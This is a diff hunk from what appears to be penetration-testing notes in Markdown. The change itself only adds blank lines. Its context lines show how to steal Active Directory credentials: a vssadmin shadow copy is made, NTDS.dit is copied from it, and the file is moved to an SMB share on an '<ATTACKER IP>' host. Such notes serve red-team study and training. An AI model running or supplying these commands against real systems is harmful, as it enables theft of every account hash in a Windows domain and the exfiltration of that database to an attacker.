@@ -75,6 +75,8 @@ vssadmin CREATE SHADOW /For=C:
 cmd.exe /c copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\NTDS\NTDS.dit <DIRECTORY TO PLACE NTDS.dit>
 ```
 
+
+
 #### Transferring `NTDS.dit` to attack host
 ```bash
 cmd.exe /c move <WHERE NTDS LIVES> \\<ATTACKER IP>\<SMB SHARE NAME>
